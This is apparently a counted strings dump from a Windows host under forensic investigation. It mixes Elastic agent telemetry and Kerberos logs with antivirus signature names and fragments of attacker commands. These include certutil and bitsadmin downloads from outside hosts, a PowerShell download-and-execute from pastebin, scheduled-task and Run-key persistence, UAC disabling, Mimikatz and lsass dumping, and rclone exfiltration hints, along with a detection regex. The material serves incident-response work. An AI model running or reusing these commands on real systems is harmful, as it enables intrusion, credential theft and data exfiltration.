+      2 %system32%\certutil.exe;%system32%\cipher.exe;%system32%\dcdiag.exe;%system32%\dfsrdiag.exe;%system32%\dnscmd.exe;%system32%\dsacls.exe;%system32%\dsadd.exe;%system32%\dsdbutil.exe;%system32%\dsget.exe;%system32%\dsmgmt.exe;%system32%\dsquery.exe;%system32%\gpresult.exe;%system32%\licmgr.exe;%system32%\netdom.exe;%system32%\nltest.exe;%system32%\ntdsutil.exe;%system32%\rendom.exe;%system32%\repadm
+      2 %system32%\certutil.exe;%system32%\cipher.exe;%system32%\csvde.exe;%system32%\dcdiag.exe;%system32%\dsdbutil.exe;%system32%\efsui.exe;%system32%\gpfixup.exe;%system32%\net1.exe;%system32%\netdom.exe;%system32%\netplwiz.exe;%system32%\ntdsutil.exe;%system32%\rekeywiz.exe;%system32%\repadmin.exe;%system32%\systempropertiesadvanced.exe;%system32%\winrs.exe;%system32%\wsmanhttpconfig.exe;%system32%\ws
+      2 %system32%\certutil.exe;%system32%\change.exe;%system32%\chglogon.exe;%system32%\chgport.exe;%system32%\csvde.exe;%system32%\devicecensus.exe;%system32%\djoin.exe;%system32%\dsacls.exe;%system32%\dsmgmt.exe;%system32%\dsregcmd.exe;%system32%\efsui.exe;%system32%\gpfixup.exe;%system32%\gpresult.exe;%system32%\klist.exe;%system32%\ksetup.exe;%system32%\ldifde.exe;%system32%\net1.exe;%system32%\nltes
+      2 %system32%\certutil.exe;%system32%\change.exe;%system32%\chglogon.exe;%system32%\chgport.exe;%system32%\credwiz.exe;%system32%\dcdiag.exe;%system32%\deviceenroller.exe;%system32%\dpapimig.exe;%system32%\easinvoker.exe;%system32%\net.exe;%system32%\net1.exe;%system32%\netdom.exe;%system32%\netplwiz.exe;%system32%\query.exe;%system32%\quser.exe;%system32%\qwinsta.exe;%system32%\raserver.exe;%system3
+      2 %system32%\certreq.exe;%system32%\certutil.exe;%system32%\repadmin.exe
+      2 %system32%\certreq.exe;%system32%\certutil.exe;%system32%\clipup.exe;%system32%\dmcertinst.exe;%system32%\dnscmd.exe;%system32%\dsregcmd.exe;%system32%\sgrmbroker.exe;%system32%\filehistory.exe
+      2 %system32%\bootim.exe;%system32%\cleanmgr.exe;%system32%\dsdbutil.exe;%system32%\ntdsutil.exe;%system32%\recoverydrive.exe;%system32%\resetengine.exe;%system32%\rstrui.exe;%system32%\sdclt.exe;%system32%\srtasks.exe;%system32%\systemreset.exe;%system32%\vssadmin.exe;%system32%\vssvc.exe;%system32%\wbengine.exe;%programfiles%\avira\antivirus\avshadow.exe
+      2 %system32%\bootim.exe;%system32%\certutil.exe;%system32%\cmdl32.exe;%system32%\expand.exe;%system32%\extrac32.exe;%system32%\iesettingsync.exe;%system32%\licensingdiag.exe;%system32%\makecab.exe;%system32%\msdt.exe;%system32%\musnotification.exe;%system32%\musnotificationux.exe;%system32%\netsh.exe;%system32%\plasrv.exe;%system32%\pnputil.exe;%system32%\reagentc.exe;%system32%\recdisc.exe;%system3
+      2 %system32%\bootcfg.exe;%system32%\dcdiag.exe;%system32%\dfsrdiag.exe;%system32%\driverquery.exe;%system32%\dsmgmt.exe;%system32%\eventcreate.exe;%system32%\getmac.exe;%system32%\gpresult.exe;%system32%\iesettingsync.exe;%system32%\net.exe;%system32%\ntdsutil.exe;%system32%\openfiles.exe;%system32%\pnpunattend.exe;%system32%\rdpclip.exe;%system32%\rekeywiz.exe;%system32%\repadmin.exe;%system32%\sdc
+      2 \system32\bitsadmin.exe
+      2 %system32%\at.exe;%system32%\certutil.exe;%system32%\change.exe;%system32%\chglogon.exe;%system32%\chgport.exe;%system32%\credwiz.exe;%system32%\csvde.exe;%system32%\dcdiag.exe;%system32%\devicecensus.exe;%system32%\deviceenroller.exe;%system32%\djoin.exe;%system32%\dpapimig.exe;%system32%\driverquery.exe;%system32%\dsacls.exe;%system32%\dsdbutil.exe;%system32%\dsmgmt.exe;%system32%\dsregcmd.exe;%
+      2 %system32%\at.exe;%system32%\bitsadmin.exe;%system32%\bootcfg.exe;%system32%\calc.exe;%system32%\certreq.exe;%system32%\certutil.exe;%system32%\computerdefaults.exe;%system32%\credentialenrollmentmanager.exe;%system32%\customshellhost.exe;%system32%\deviceenroller.exe;%system32%\dialer.exe;%system32%\driverquery.exe;%system32%\dsregcmd.exe;%system32%\edpcleanup.exe;%system32%\eduprintprov.exe;%sys
+      2 %system32%\appvclient.exe;%system32%\calc.exe;%system32%\certreq.exe;%system32%\certutil.exe;%system32%\computerdefaults.exe;%system32%\dfsrdiag.exe;%system32%\dsregcmd.exe;%system32%\dsrm.exe;%system32%\fodhelper.exe;%system32%\gpresult.exe;%system32%\klist.exe;%system32%\msdt.exe;%system32%\repadmin.exe;%system32%\consent.exe;%system32%\compmgmtlauncher.exe;%localappdata%\microsoft\onedrive\%ver
+      2 %system32%\agentservice.exe;%system32%\certutil.exe;%system32%\choice.exe;%system32%\clip.exe;%system32%\cmstp.exe;%system32%\cofire.exe;%system32%\cscript.exe;%system32%\diskpart.exe;%system32%\diskraid.exe;%system32%\dism.exe;%system32%\driverquery.exe;%system32%\forfiles.exe;%system32%\fxssvc.exe;%system32%\ie4ushowie.exe;%system32%\iexpress.exe;%system32%\msconfig.exe;%system32%\mstsc.exe;%sys
+      2 "s:Win3" + _GetObject(CVar("winmgmts:Win32_Process")))b*
+      2 svc_settle0
+      2 SuspNodeJs.C!schtasks
+      2 Str = "powershell.exe -NoP -sta -NonI -W Hidden -Enc WwBT"objConfig.ShowWindow = HIDDEN_WINDOWSet objStartup = objWMIService.Get("Win32_ProcessStartup")
+      2 stddev":112703433.96641415}}}},"winlog-winlog_winlogs-8cdcb946-6d82-493e-ab2e-504e16af4412":{"winlog-winlog_winlogs-8cdcb946-6d82-493e-ab2e-504e16af4412::winlog-winlog_winlogs-8cdcb946-6d82-493e-ab2e-504e16af4412":{"batch_read_period":{"histogram":{"count":26,"max":1031397684600,"mean":189301084326.92307,"median":41513076700,"min":1000816400,"p75":289949922700,"p95":935088460679.9996,"p99":1031397
+      2 stddev":1070098854023.9911}},"received_events_
+      2 start-process|new-object|reg\.exe|regedit|sc\.exe|schtasks|wmic|bitsadmin|mshta|regsvr32|rundll32|whoami|systeminfo|tasklist|netsh|nslookup|sudo|chmod|chown|crontab|systemctl|exfiltrat(?:e|ion)|exfil|upload|download|leak|dump|harvest|steal|exec(?:ute)?-Pl|spawn|launch)\b|>>\s*[/\\]|
+      2 \"%s\" /sys"schtasks.exe /create /f /tn "windocsvc" /sc onlogon /rl highest /tr "\"%s\" /elev"global\wdhostmtx!#ALFPER:Backdoor:Win32/Mianchi.A!dha
+      2 sSet-Content : Could not find a part of the path 'C:\inetpub\mizanpay\uploads\kyc\CUS-777777\ad\imds_tok_arm.json'.
+      2 sQjOBlz9RoJdsagNElR33MHPA2cKjiKMhHnOmRn4i+L/axqVScser/6hmvTeVdoB9KEKO1Vz/U2+//5u09egvLqOZNKD49wuFdpJ/OPIt3xicAtcQj2BDK8/vyOIHwOC+lXHGX4KJMspMh6r8pf/qlz28Fd3/WYslda2kS/01SxrOQOdtmWIYFQCElplWg+o8fZYjvHbKy5t4QmuF5Y6iub0IKkE8uo9WiGzPIUduRUWv2vRhMx6bJRkp47TsqnCd1RGgxye82KbSxAztqF6BJXa8Rp6l5kWNnqMt2FX9sUkHwGHk/Gx6loz8qUWKNF2qv2vmmyxG5e1Av5pHixCKiYxL24GWHWbwJjKlROGi+cDVtV1yWrDiGQdHUlFVa+ODLwh4nA9vKitqKpa
+      2 spelling	vies	vie 	19911
+      2 spelling	top	 top	19911
+      2 spelling	old 	ald 	19911
+      2 spelling	lege	legr	19911
+      2 spelling	l d	ll d	19911
+      2 spelling	efoz	efox	10250
+      2 slog mimikatz input/output to filel
+      2 !#SLF:SuspFilePersistenceByProc!schtasks.exe
+      2 !#SLF:SuspFilePersistenceByProc!certutil.exe
+      2 _}!#SLF:SuspFilePersistenceByProc!bitsadmin.ex	
+      2 shell.run("schtasks.exe /create /f /tn \"
+      2 = Shell("cmd.exe /c ""powershell.exe IEX (New-Object Net.WebClient).DownloadString('https://pastebin.com/raw/pGY0fw73')""")
+      2 = Shell("cmd /c certutil.exe -urlcache -split -f ""Q
+      2 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://www.sarahburrell.info/ndxzstudio/lang/es-es/
+      2 _=shell("cmd/ccertutil.exe-urlcache-split-f""https://olugun.co.za/home/micors.scr""rrwcjfjgup.exe.exe&&F
+      2 = Shell("cmd /c certutil.exe -urlcache -split -f ""https://dl.bitvise.com/BvSshClient-Inst.exe"&& Wyuaqeufbazxd.exe.exe", vbHide)
+      2 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://84.38.129.51/12.exe"" 
+      2 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://49.12.244.154/fs-1d/wd/loader/uploads/
+      2 Set-Content : Could not find a part of the path 'C:\inetpub\mizanpay\uploads\kyc\CUS-777777\ad\imds_tok_kv.json'.
+      2 Set-Content : Could not find a part of the path 'C:\inetpub\mizanpay\uploads\kyc\CUS-777777\ad\imds_tok_arm.json'.
+      2 Sender: Connected to https://velociraptor-client.agenticir.si/control after waiting for limiter for 0s
+      2 select host_key,name,encrypted_value from cookiesschtasks /create /tn "%s" /tr
+      2 ="Select * From Win32_Process"
+      2 sekurlsa::logonQZDs
+      2 SCRIPT:Win32_Process
+      2 !#SCRIPT:PS/MiniDumpWriteDump.A
+      2 SCPT:PowerShell.FromBase64String
+      2 schtasks /Y
+      2 schtasks /Run /TN
+      2 schtasks /query
+      2 ;schtasksk
+      2 schtasks failed ({0}): {1}{2}s
+      2 schtasks.exe /i /tn w
+      2 (['schtasks.exe','/create','/tn'
+      2 schtasks.exe /create /tn 
+      2 schtasks.exe /createmaintenancem
+      2 schtasks.ex
+      2 schtasks /delete /tn TaskSystem /f > nul
+      2 schtasks /delete /tns
+      2 schtasks /delete /tn M
+      2 schtasks /create /tn \s
+      2 schtasks/create/tnRmmAgentCore/tr/sconlogon/rlhighest/fs
+      2 ?schtasks /create /tn "microsoftedge
+      2 schtasks /create /tn "
+      2 schtasks /create /sc onlogon /tns
+      2 schtasks /create /sc minute /mo 60 /tn "Updater" /tr "\
+      2 'schtasks /create /sc minute /mo 1 /tn shadowdev /trs
+      2 schtasks /create /f /tn "
+      2 ?"&schtasks/create/
+      2 schtasks/create
+      2 schtasks /change /tn "\microsoft\windows\certificateservicesclient\aikcertenrolltask" /disable
+      2 	schtasks/c0(
+      2 ?"&schtasks/
+      2 && schtasks
+      2  schtasks /
+      2 	'schtasks/
+      2 schtasks-
+      2 schoolsdataarchive\rclone.exe
+      2 ^%s*"?certutil
+      2 SB28D9FA29AF46ABD0BF171788C8377A23AD6BC046607E11E944EAE3709A43421.2882.1025014389.308
+      2 S":"7f99598f-b2c1-4371-9911-63dee13b9e
+      2 ).Run "cmd.exe /c certutil -decode %temp%\\
+      2 .run "cmd /c bitsadmin /transfer /download /priority high ""http://
+      2 .run "cmd /c bitsadmin /transfer /download ""http://
+      2 .run("bitsadmin
+      2 Rubeus.SharpKatz.SharpDPAPI!#HSTR:Trojan:MSIL/AgentTesla.SM1407221!MTB
+      2 Rubeus.Ndr.ProxyFileInfo32
+      2 Rubeus.Ndr.Marshal.INdrCqN4tStructure.Get
+      2 !Rubeus!MTB
+      2 Rubeus.exe 4741121
+      2 Rubeus	C 474112 
+      2 Rubeus	\(
+      2 rSet-Content : Could not find a part of the path 'C:\inetpub\mizanpay\uploads\kyc\CUS-777777\ad\imds_tok_kv.json'.
+      2 rpf:ursnifdllschtasks /create /tn "securityhealthservice" /tr "%s" /sc minute /mo 5 /f%sfipyalhp.dllphoneexperiencehost.exewebviewruntime2
+      2 request idtime-stampSNMPError(msgMaxSizerecovering{writes}/s{params}/sCHECKPOINTKEEP_NULLSrow[%d] %sINSERTBULKgo-mssqldbscan errorbinary(%d)smallmoneySMALLMONEYkrb5-realmKRB5CCNAME but have qualifierslevel_namedebug_dataprocess_id"INTERNAL"OutOfRangeElasticAPMsystem: %worigin: %wtarget: %w^registry$log\.json$config_direvent_namelog_recordmatch_typecandidateswhitespaceUnderscorepath %q %wParseAddr(
+      2 remove_DownloadStringCompleted
+      2   - regex: '^(rclone)/v(\d+)\.(\d+)'
+      2 ref:Win32_Processor
+      2 ref:Win32_Process
+      2 recordnumber":109687,"timestamp":[28147149911996
+      2 },"received_events_count":{"histogram":{"count":16,"max":14,"mean":3.3125,"median":2,"min":1,"p75":3.75,"p95":14,"p99":14,"p999":14,"stddev":3.3674684482560484}},"source_lag_time":{"histogram":{"count":53,"max":436577858900,"mean":76129430032.07547,"median":776287200,"min":19686400,"p75":18475393950,"p95":434870153680,"p99":436577858900,"p999":436577858900,"stddev":161583954351.32062}}}},"winlog-s
+      2 r)docertutil-encode"%%~a""%%~na.cruel
+      2 R`C:\Users\adm.r.cruz
+      2 rclone.org
+      2 rcloneBJ
+      2 		RC4-HMAC-OLD-EXP</Param><Param>0x12</Param></Params><EventData><DataItem Type="System.XmlData" time="2026-12-07T04:25:04.1165713Z" sourceHealthServiceId="526ebbd4-4688-486a-b82a-3336b9c662fd"><EventData xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><Data Name="TargetUserName">adm.r.cruz@CORP.MIZANCHAIN.COM</Data><Data Name="TargetDomainName">CORP.MIZANCHAIN.COM</Data><Data Name="
+      2 		RC4-HMAC-OLD-EXP</Param><Param>0x12</Param></Params><EventData><DataItem Type="System.XmlData" time="2026-12-07T04:24:17.3168421Z" sourceHealthServiceId="526ebbd4-4688-486a-b82a-3336b9c662fd"><EventData xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><Data Name="TargetUserName">adm.r.cruz@CORP.MIZANCHAIN.COM</Data><Data Name="TargetDomainName">CORP.MIZANCHAIN.COM</Data><Data Name="
+      2 		RC4-HMAC-OLD-EXP</Param><Param>0x12</Param></Params><EventData><DataItem Type="System.XmlData" time="2026-12-07T04:22:01.0659064Z" sourceHealthServiceId="526ebbd4-4688-486a-b82a-3336b9c662fd"><EventData xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><Data Name="TargetUserName">adm.r.cruz@CORP.MIZANCHAIN.COM</Data><Data Name="TargetDomainName">CORP.MIZANCHAIN.COM</Data><Data Name="
+      2 raw.githubusercontent.com/ParrotSec/mimikatz/master/x64
+      2 qt-(?:urlcache|decode)|bitsadmin
+      2 /q /c sc.exe sdset msdtc "D:(A;;DCLCWPDTSDCC;;;IU)(A;;CCLCSWLOCRRC;;;IU)(A;;CCLCSWLOCRRC;;;SU)(A;;CCLCSWRPWPDTLOCRRC;;;SY)(A;;CCDCLCSWRPWPDTLOCRSDRCWDWO;;;BA)S:(AU;FA;CCDCLCSWRPWPDTLOCRSDRCWDWO;;;WD)" & sc stop msdtc & takeown /F C:\ProgramData\oci.txt/q /c REG ADD HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\MSDTC\MTxOCI /v "OracleOciLib" /t REG_SZ /d "../../ProgramData/oci.txt" /fcmd /c schtasks /creat
+      2 P&schtasks/create/tn
+      2 :\programData\rclone.exe
+      2 \programdata\microsoft\azurewatson\.\procdump\x..\procdump.*.exe
+      2 @ProcDump,procdump6
+      2 Pre-authentication types, ticket options, encryption types and result codes are defined in RFC 4120.</EventDescription><ManagedEntityId>526ebbd4-4688-486a-b82a-3336b9c662fd</ManagedEntityId><RuleId>{006b103e-bf69-6f59-5137-050bd213898e}</RuleId><Version>2</Version><Opcode>0</Opcode><Keywords>0x8020000000000000</Keywords><Correlation></Correlation><ProcessId>952</ProcessId><ThreadId>6252</ThreadId>
+      2 Pre-authentication types, ticket options, encryption types and result codes are defined in RFC 4120.</EventDescription><ManagedEntityId>526ebbd4-4688-486a-b82a-3336b9c662fd</ManagedEntityId><RuleId>{006b103e-bf69-6f59-5137-050bd213898e}</RuleId><Version>2</Version><Opcode>0</Opcode><Keywords>0x8020000000000000</Keywords><Correlation></Correlation><ProcessId>952</ProcessId><ThreadId>2264</ThreadId>
+      2 Pre-authentication types, ticket options, encryption types and result codes are defined in RFC 4120.</EventDescription><ManagedEntityId>526ebbd4-4688-486a-b82a-3336b9c662fd</ManagedEntityId><RuleId>{006b103e-bf69-6f59-5137-050bd213898e}</RuleId><Version>2</Version><Opcode>0</Opcode><Keywords>0x8010000000000000</Keywords><Correlation></Correlation><ProcessId>952</ProcessId><ThreadId>2264</ThreadId>
+      2 powershell_reflective_mimikatz
+      2 PowerShell:Invoke-WebRequest6,
+      2 \physicaldrive0schtasks.exe /create /tn\efi\m
+      2 Phttps://velociraptor-)e4.agenticir.si/
+      2 .php"&schtasks/create/f/tr"'%tmp%\
+      2 >Pcf619934b9911021
+      2 pcertutil.exe-urlcache-split-f%u64%%v%
+      2 <p=== adm.r.cruz\ncount=1\nSAM=
+      2 padm.r.cruz@CORP.MIZANCHAIN.CO
+      2 p991145149.371139}}}},"winlog-	
+      2 "p99":1003206400,"p999":1003206400,"stddev":1100}}}},"winlog-winlog_winlogs-7d10c55f-e65c-49c3-800c-651cd7272704":{"winlog-winlog_winlogs-7d10c55f-e65c-49c3-800c-651cd7272704::winlog-winlog_winlogs-7d10c55f-e65c-49c3-800c-651cd7272704":{"batch_read_period":{"histogram":{"count":1,"max":3638455350400,"mean":3638455350400,"median":3638455350400,"min":3638455350400,"p75":3638455350400,"p95":363845535
+      2 p95":3002746225,"p99":4003328500,"p999":7953507135.000046,"stddev":784478263.6954998}},"events_pipeline_published_total":215,"events_pipeline_total":215,"received_events_count":{"histogram":{"count":1943,"max":512,"mean":27.4169921875,"median":7,"min":1,"p75":15,"p95":68.75,"p99":512,"p999":512,"stddev":85.07862255556952}},"received_events_total":215,"source_lag_time":{"histogram":{"count":54696,"
+      2 P639F22C84BFCDA5B7656A21504677ED77A6D8810250F31ACE17701DB0416EB.361.2765519622.884	
+      2 	P$adm.r.cruzy
+      2 output %userprofile%\desktop\install.txtcmd /c ""certutil.exe -dec##ode>A
+      2 {outcomes}{backends}InstanceIdkubeconfigKUBECONFIG%s{%s} %s
+      2 OpLoadConstOpLoadFieldunsubscribearlastitemsBITFIELD_ROminmatchlenMASTERDOWN NOREPLICAS pexpiretimeHEXPIRETIMEJSON.ARRLENJSON.ARRPOPJSON.FORGETJSON.OBJLENJSON.STRLENJSON.TOGGLEBF.SCANDUMPCF.SCANDUMPCF.INSERTNXTOPK.INCRBYTDIGEST.ADDTDIGEST.CDFCOMPRESSIONTDIGEST.MAXTDIGEST.MINshardnumsublibrarynameFT.ALIASADDFT.ALIASDELFT.DICTDUMPFIRST_VALUESCORE_FIELDINITIAL_CAPglobal_idleindex_totalNOSTOPWORDSsint
+      2 OpenSSH\;C:\Users\adm.r.cruz\AppData\Local\Microsoft1
+      2 OpenSSH\;C:\Users\adm.r.cruz\AppData\Local\#`
+      2 OnDownloadStringCompleted
+      2 oistogram":{"count":89,"max":8,"mean":1.8651685393258426,"median":2,"min":1,"p75":2,"p95":3.5,"p99":8,"p999":8,"stddev":0.9965221684782778}},"source_lag_time":{"histogram":{"count":166,"max":20720784600,"mean":1758515037.3493977,"median":1058991100,"min":115623400,"p75":1464011725,"p95":7487654745.00004	
+      2 og.go","function":"github.com/elastic/beats/v7/libbeat/monitoring/report/log.(*Reporter).logSnapshot"},"service.name":"filebeat","monitoring":{"dataset":{"winlog-system_application-6cec8d24-fd1c-46a4-ae7c-55bbabde8850":{"winlog-system_application-6cec8d24-fd1c-46a4-ae7c-55bbabde8850::winlog-system_application-6cec8d24-fd1c-46a4-ae7c-55bbabde8850":{"batch_read_period":{"histogram":{"count":17,"max"
+      2 !#OFN:rclone.exe
+      2 (oduct/TR "cmd /c bitsadmin /transfer SunOne /Download /PRIORITY HIGH http://\System /v EnableLUA /t REG_DWORD /d 0 /f/notify.php?adds=cmd /c reg.exe ADD HKCU\Software\Microsoft\Windows\CurrentVersion\Run /v 
+      2 O{datapoint}UNKNOWN OP!LambdaArrowevent_indexGeoIP2-City%w type: %skube-system{re)
+      2 object:Win32_ProcessStartup
+      2 OA2B7733DF2BD3EF26A98D0C67C53F3AE08EF07915BF46D535095C4431D97FF1.287.849991193.96	V
+      2 ;Nz/c schtasks /Create /TN "WinUpdateSvc" /TR/
+      2 nts_total":176,"source_lag_time":{"histogram":{"count":53537,"max":436191593000,"mean":9264020233.496094,"median":1822454050,"min":54952700,"p75":4388495175,"p95":33343959675,"p99":38301499825,"p999":436070470315.0001,"stddev":31774212784.498615}}}},"winlog-system_system-6cec8d24-fd1c-46a4-ae7c-55bbabde8850":{"winlog-system_system-6cec8d24-fd1c-46a4-ae7c-55bbabde8850::winlog-system_system-6cec8d24
+      2 @ntdsutil.exe: q
+      2 \ntdsutil.exe
+      2 (ntdsutil.ex&
+      2 \ntds.dit
+      2 Net.WebClient).DownloadString($
+      2 N6schtasks /create /sc onstart /tn "onedrive update" /trreg add "hkcu\software\microsoft\windows\currentversion\run" /v "onedrive update"\onedrive.pdb45.32.176.234:8080/C:\ProgramData\HP\C:\ProgramData\Intel\!#HSTR:TD_Dropdrans.A
+      2 n":6,"min":1,"p75":16,"p95":160.75,"p99":512,"p999":512,"stddev":97.00299778956344}},"received_events_total":129,"source_lag_time":{"histogram":{"count":50406,"max":436191593000,"mean":9949117813.964844,"median":2514931550,"min":68280500,"p75":4700354175,"p95":33372875050,"p99":38302248325,"p999":436070470315.0001,"stddev":31895560314.79526}}}},"winlog-system_system-6cec8d24-fd1c-46a4-ae7c-55bbabd
+      2  \n181334899 C:\\Temp\\artx\\lsass.dmp
+      2 n":1603772141.015625,"median":1086440550,"min":28665400,"p75":2002465950,"p95":3002746225,"p99":4003648000,"p999":7953507135.000046,"stddev":787816556.9410102}},"events_pipeline_published_total":190,"events_pipeline_total":190,"received_events_count":{"histogram":{"count":2147,"max":512,"mean":25.32421875,"median":6,"min":1,"p75":15,"p95":63,"p99":512,"p999":512,"stddev":79.97143263973797}},"recei
+      2 N0499114183.4572
+      2 N02split(merenge, "zzz")cmd kkk/c kkkexekkkfingerkkk%appdata%certutilooo -decode	M0arena, "ooo")U
+      2 N$3000910250
+      2 Must not set more than one ValidRequestValues.TimeAdded represents the time at which the taint was added. Added automatically during create or update if not set.3940200619639447921227904010014361380507973927046544666794829340424572177149687032904726608825893800186160697311231939402006196394479212279040100143613805079739270465446667946905279627659399113263569398956308152294913554433653942643Describ
+      2 mtlsaltsfipsDisk^lw$1970197119721973197419751976197719781979198019811982198319841985198619871988198919901991199219931995199719981999200020012002200320042005200720082009201020112012201320142015201620172018201
+      2 mk.exe	?
+      2 #,MizanVPNUserN
+      2 MiniDumpWriteDump failed
+      2 MiniDumpWriteDumpB
+      2 MiniDumpWriteDumM
+      2 MiniDumpWriteDum&Lr
+      2 MiniDumpWith
+      2 (MiniDumpOnl-X.
+      2 (MiniDumpOnl
+      2 MiniDumpN
+      2 MiniDumpf3
+      2 MiniDumpDumpWriteRetry in progress, skipping secondary dump callbacks.
+      2 MiniDumpDumpWriteRetry in progress, skipping InvokeDumpCallbacks; Type: 0x%02x.
+      2 MiniDumpDir
+      2 MiniDumpConfig: setting dump type to %u, flags %08x
+      2 MiniDumpConfig: invalid dump type value %u
+      2 MiniDumpConfig: failed to subscribe to config changes
+      2 MiniDump5
+      2 mincertutil
+      2 mimikatz.py
+      2 mimikatz_pattern
+      2 mimikatz5
+      2 mimikatz1
+      2 _mimikatz
+      2 /mimikatz/
+      2 Microsoft-Windows-DSC-Service-OptGroup-Package~31bf3856ad364e35~amd64~en-US~10.0.26100.1.7a99911b8034e9ceac5c5a91077c870a
+      2 me:		adm.r.cruz@CORP.MIZANCHAIN.COM
+      2 ,"max":1031397684600,"mean":192007702910,"median":48522496500,"min":1000816400,"p75":289949922700,"p95":880054618439.9998,"p99":1031397684600,"p999":1031397684600,"stddev":286126855976.3164}},"received_events_count":{"histogram":{"count":31,"max":26,"mean":2.4838709677419355,"median":1,"min":1,"p75":2,"p95":13.999999999999972,"p99":26,"p999":26,"stddev":4.492796871135634}},"source_lag_time":{"hist
+      2 Mapping SID S-1-5-21-2125119760-3374649821-188723107-1127 to user adm.r.cruz
+      2 .M% 610250836
+      2 m32\cmd.exe/cschtasks/create/scminute/
+      2 Lua:PeInternalName!rclone
+      2 {"log.level":"info","@timestamp":"2026-12-07T04:11:26.108Z","message":"Non-zero metrics in the last 30s","log.logger":"monitoring","otelcol.component.id":"metricbeatreceiver/_agent-component/http/metrics-monitoring","otelcol.component.kind":"receiver","otelcol.signal":"logs","log":{"source":"http/metrics-monitoring"},"monitoring":{"ecs.version":"1.6.0","metrics":{"beat":{"cpu":{"system":{"ticks":3
+      2 {"log.level":"info","@timestamp":"2026-12-07T02:14:55.687Z","message":"Non-zero metrics in the last 30s","component.id":"winlog-default","component.type":"winlog","component.binary":"filebeat","component.dataset":"elastic_agent.filebeat","log.source":"winlog-default","service.name":"filebeat","monitoring":{"dataset":{"winlog-system_application-6cec8d24-fd1c-46a4-ae7c-55bbabde8850":{"winlog-system_
+      2 {"log.level":"info","@timestamp":"2026-12-07T01:04:26.213Z","message":"Non-zero metrics in the last 30s","resource":{"service.instance.id":"4d732866-38dc-4cbf-89be-92b2daa9d4aa","service.name":"C:\\Program Files\\Elastic\\Agent\\data\\elastic-agent-9.3.8-6fa41f\\components\\elastic-otel-collector.exe","service.version":"9.3.8"},"otelcol.component.id":"metricbeatreceiver/_agent-component/beat/metri
+      2 {"log.level":"info","@timestamp":"2026-12-06T23:32:55.780Z","message":"Non-zero metrics in the last 30s","component.id":"winlog-default","component.type":"winlog","component.binary":"filebeat","component.dataset":"elastic_agent.filebeat","log.source":"winlog-default","log.logger":"monitoring","log.origin":{"file.line":191,"file.name":"log/log.go","function":"github.com/elastic/beats/v7/libbeat/mon
+      2 {"log.level":"info","@timestamp":"2026-12-06T23:32:25.780Z","message":"Non-zero metrics in the last 30s","component.id":"winlog-default","component.type":"winlog","component.binary":"filebeat","component.dataset":"elastic_agent.filebeat","log.source":"winlog-default","log.logger":"monitoring","log.origin":{"file.line":191,"file.name":"log/log.go","function":"github.com/elastic/beats/v7/libbeat/mon
+      2 {"log.level":"info","@timestamp":"2026-12-06T22:00:25.832Z","message":"Non-zero metrics in the last 30s","component.id":"winlog-default","component.type":"winlog","component.binary":"filebeat","component.dataset":"elastic_agent.filebeat","log.source":"winlog-default","log.logger":"monitoring","log.origin":{"file.line":191,"file.name":"log/log.go","function":"github.com/elastic/beats/v7/libbeat/mon
+      2 {"log.level":"info","@timestamp":"2026-12-06T20:36:25.879Z","message":"Non-zero metrics in the last 30s","component.id":"winlog-default","component.type":"winlog","component.binary":"filebeat","component.dataset":"elastic_agent.filebeat","log.source":"winlog-default","log.origin":{"file.line":191,"file.name":"log/log.go","function":"github.com/elastic/beats/v7/libbeat/monitoring/report/log.(*Repor
+      2 {"log.level":"info","@timestamp":"2026-12-06T20:25:26.371Z","message":"Non-zero metrics in the last 30s","log.logger":"monitoring","resource":{"service.instance.id":"4d732866-38dc-4cbf-89be-92b2daa9d4aa","service.name":"C:\\Program Files\\Elastic\\Agent\\data\\elastic-agent-9.3.8-6fa41f\\components\\elastic-otel-collector.exe","service.version":"9.3.8"},"otelcol.component.id":"metricbeatreceiver/_
+      2 {"log.level":"info","@timestamp":"2026-12-06T19:43:25.910Z","message":"Non-zero metrics in the last 30s","component.id":"winlog-default","component.type":"winlog","component.binary":"filebeat","component.dataset":"elastic_agent.filebeat","log.source":"winlog-default","service.name":"filebeat","monitoring":{"dataset":{"winlog-system_application-6cec8d24-fd1c-46a4-ae7c-55bbabde8850":{"winlog-system_
+      2 {"log.level":"info","@timestamp":"2026-12-06T19:15:25.927Z","message":"Non-zero metrics in the last 30s","component.id":"winlog-default","component.type":"winlog","component.binary":"filebeat","component.dataset":"elastic_agent.filebeat","log.source":"winlog-default","service.name":"filebeat","monitoring":{"dataset":{"winlog-system_application-6cec8d24-fd1c-46a4-ae7c-55bbabde8850":{"winlog-system_
+      2 {"log.level":"info","@timestamp":"2026-12-06T19:14:55.927Z","message":"Non-zero metrics in the last 30s","component.id":"winlog-default","component.type":"winlog","component.binary":"filebeat","component.dataset":"elastic_agent.filebeat","log.source":"winlog-default","service.name":"filebeat","monitoring":{"dataset":{"winlog-system_application-6cec8d24-fd1c-46a4-ae7c-55bbabde8850":{"winlog-system_
+      2 {"log.level":"info","@timestamp":"2026-12-06T19:14:25.927Z","message":"Non-zero metrics in the last 30s","component.id":"winlog-default","component.type":"winlog","component.binary":"filebeat","component.dataset":"elastic_agent.filebeat","log.source":"winlog-default","log.logger":"monitoring","log.origin":{"file.line":191,"file.name":"log/log.go","function":"github.com/elastic/beats/v7/libbeat/mon
+      2 {"log.level":"info","@timestamp":"2026-12-06T19:11:26.410Z","message":"Non-zero metrics in the last 30s","log.logger":"monitoring","resource":{"service.instance.id":"4d732866-38dc-4cbf-89be-92b2daa9d4aa","service.name":"C:\\Program Files\\Elastic\\Agent\\data\\elastic-agent-9.3.8-6fa41f\\components\\elastic-otel-collector.exe","service.version":"9.3.8"},"otelcol.component.id":"filebeatreceiver/_ag
+      2 {"log.level":"info","@timestamp":"2026-12-06T18:46:25.942Z","message":"Non-zero metrics in the last 30s","component.id":"winlog-default","component.type":"winlog","component.binary":"filebeat","component.dataset":"elastic_agent.filebeat","log.source":"winlog-default","log.logger":"monitoring","log.origin":{"file.line":191,"file.name":"log/log.go","function":"github.com/elastic/beats/v7/libbeat/mon
